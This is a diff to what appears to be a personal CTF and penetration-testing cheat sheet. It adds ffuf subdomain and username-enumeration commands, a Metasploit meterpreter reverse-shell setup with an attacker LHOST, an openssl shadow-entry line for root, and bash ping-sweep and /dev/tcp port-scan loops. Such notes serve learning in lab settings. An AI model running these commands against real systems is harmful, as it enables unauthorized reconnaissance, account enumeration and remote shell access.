@@ -48,6 +48,26 @@ Low-hanging fruits can be discovered this way, also sometimes finds interesting 
 nikto -h http://<target>
 ```
 
+## Subdomain Enumeration
+```bash
+# General Syntax
+ffuf -w <wordlist> -u http://<targetDomain>/ -H "Host:FUZZ.<targetDomain>" -fw 6
+
+# Example
+ffuf -w /usr/share/wordlists/SecLists/Discovery/DNS/subdomains-top1million-110000.txt -u http://<targetDomain>/ -H "Host:FUZZ.<targetDomain>" -fw 6
+```
+
+## Username FuZZing
+It might be possible to enumerate existing users.  
+For example if there is a signup page that gives immediate response if a user already exists upon entering a username, you can abuse that feature to enumerate available users.
+```bash
+# General Syntax
+ffuf -w <wordllist> -X POST -d "<parametersOfPOST>" -H "Content-Type: application/x-www-form-urlencoded" -u http://<target>/customers/signup -mr "<StringInResponseToLookFor"
+
+# Example
+ffuf -w /usr/share/wfuzz/wordlist/others/names.txt -X POST -d "username=FUZZ&email=x&password=x&cpassword=x" -H "Content-Type: application/x-www-form-urlencoded" -u http://10.10.7.151/customers/signup -mr "username already exists"
+```
+
 ## Detection of SQLi
 In many CTFs a SQL injection is possible at some point. Detecting it can be hard, but I have found a few things that helped me.  
 Inside the "[PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/)" Repository quite a few helpful lists are available, that can be used in combination with Burp for example.  
@@ -110,6 +130,9 @@ find / -writable 2>/dev/null | cut -d "/" -f 2,3 | grep -v proc | sort -u
 ### Windows
 
 # Installation
+
+
+# Command & Control
 ## Metasploit
 Metasploit can be used for several Vulnerability exploits. Since it fits to every chapter I added it here.  
 
@@ -139,7 +162,7 @@ set payload linux/x64/meterpreter/reverse_tcp
 set payload windows/meterpreter/reverse_tcp
 
 set LHOST=<attackerIP>
-set LPORT=6666
+set LPORT=<ListeningPort>
 
 exploit
 
@@ -153,7 +176,7 @@ exploit
 
 ```
 
-# Command & Control
+
 # Misc
 ## List Creation
 You can create wordlists on-the-fly using crunch.  
@@ -179,4 +202,20 @@ So I came up with the following:
 ```bash
 # The filename is "script" and the "FUZZ" part will be tested from the wordlist. -fc 404 means that this response code will be ignored.
 ffuf -u http://<target>/scripts/script.FUZZ -w extensions.txt -fc 404
+```
+
+## Generate a shadow Password with openssl
+```bash
+# Creates an entry inside the Shadow file for user root with password 1234
+openssl passwd -1 -salt root 1234
+```
+
+## NMAP Alternative
+If you find yourself ever in the situation that NMAP is not available, thats the way to go (only works on Linux).
+```bash
+# Searches for available Hosts
+for i in {1..255}; do (ping -c 1 192.168.1.${i} | grep "bytes from" &); done
+
+# Enumerates available TCP Ports on given Host
+for i in {1..65535}; do (echo > /dev/tcp/192.168.1.1/$i) >/dev/null 2>&1 && echo $i is open; done
 ```
